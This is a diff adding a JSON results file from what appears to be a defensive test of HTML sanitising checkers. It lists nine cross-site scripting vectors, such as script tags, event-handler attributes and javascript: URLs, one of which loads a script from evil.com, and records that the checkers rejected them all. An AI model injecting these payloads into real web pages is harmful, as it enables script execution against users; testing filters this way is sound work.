@@ -1,0 +1,129 @@
+{
+  "vectors": [
+    {
+      "vector": "<script>alert(\"xss\")</script>",
+      "xss_hits": [
+        "script tag"
+      ],
+      "svg_checker_ok": true,
+      "svg_checker_score": 100.0,
+      "svg_checker_crashed": false,
+      "style_checker_ok": false,
+      "style_checker_score": 75.0,
+      "style_checker_crashed": false,
+      "rejected_by_checkers": true
+    },
+    {
+      "vector": "<script src=\"https://evil.com/payload.js\"></script>",
+      "xss_hits": [
+        "script tag"
+      ],
+      "svg_checker_ok": true,
+      "svg_checker_score": 100.0,
+      "svg_checker_crashed": false,
+      "style_checker_ok": false,
+      "style_checker_score": 75.0,
+      "style_checker_crashed": false,
+      "rejected_by_checkers": true
+    },
+    {
+      "vector": "<img onerror=\"alert(1)\" src=\"x\">",
+      "xss_hits": [
+        "onerror"
+      ],
+      "svg_checker_ok": false,
+      "svg_checker_score": 85.7,
+      "svg_checker_crashed": false,
+      "style_checker_ok": false,
+      "style_checker_score": 75.0,
+      "style_checker_crashed": false,
+      "rejected_by_checkers": true
+    },
+    {
+      "vector": "<div onclick=\"alert(1)\">click</div>",
+      "xss_hits": [
+        "onclick"
+      ],
+      "svg_checker_ok": true,
+      "svg_checker_score": 100.0,
+      "svg_checker_crashed": false,
+      "style_checker_ok": false,
+      "style_checker_score": 62.5,
+      "style_checker_crashed": false,
+      "rejected_by_checkers": true
+    },
+    {
+      "vector": "<body onload=\"alert(1)\">",
+      "xss_hits": [
+        "onload"
+      ],
+      "svg_checker_ok": true,
+      "svg_checker_score": 100.0,
+      "svg_checker_crashed": false,
+      "style_checker_ok": false,
+      "style_checker_score": 75.0,
+      "style_checker_crashed": false,
+      "rejected_by_checkers": true
+    },
+    {
+      "vector": "<a href=\"javascript:alert(1)\">click</a>",
+      "xss_hits": [
+        "javascript URL"
+      ],
+      "svg_checker_ok": true,
+      "svg_checker_score": 100.0,
+      "svg_checker_crashed": false,
+      "style_checker_ok": false,
+      "style_checker_score": 62.5,
+      "style_checker_crashed": false,
+      "rejected_by_checkers": true
+    },
+    {
+      "vector": "<iframe src=\"javascript:alert(1)\"></iframe>",
+      "xss_hits": [
+        "javascript URL"
+      ],
+      "svg_checker_ok": true,
+      "svg_checker_score": 100.0,
+      "svg_checker_crashed": false,
+      "style_checker_ok": false,
+      "style_checker_score": 75.0,
+      "style_checker_crashed": false,
+      "rejected_by_checkers": true
+    },
+    {
+      "vector": "<svg onload=\"alert(1)\">",
+      "xss_hits": [
+        "onload"
+      ],
+      "svg_checker_ok": true,
+      "svg_checker_score": 100.0,
+      "svg_checker_crashed": false,
+      "style_checker_ok": false,
+      "style_checker_score": 75.0,
+      "style_checker_crashed": false,
+      "rejected_by_checkers": true
+    },
+    {
+      "vector": "<details open ontoggle=\"alert(1)\">",
+      "xss_hits": [
+        "ontoggle"
+      ],
+      "svg_checker_ok": true,
+      "svg_checker_score": 100.0,
+      "svg_checker_crashed": false,
+      "style_checker_ok": false,
+      "style_checker_score": 75.0,
+      "style_checker_crashed": false,
+      "rejected_by_checkers": true
+    }
+  ],
+  "all_rejected": true,
+  "no_crashes": true,
+  "control": {
+    "clean_html_svg_ok": true,
+    "clean_html_style_ok": false,
+    "clean_html_svg_crashed": false,
+    "clean_html_style_crashed": false
+  }
+}
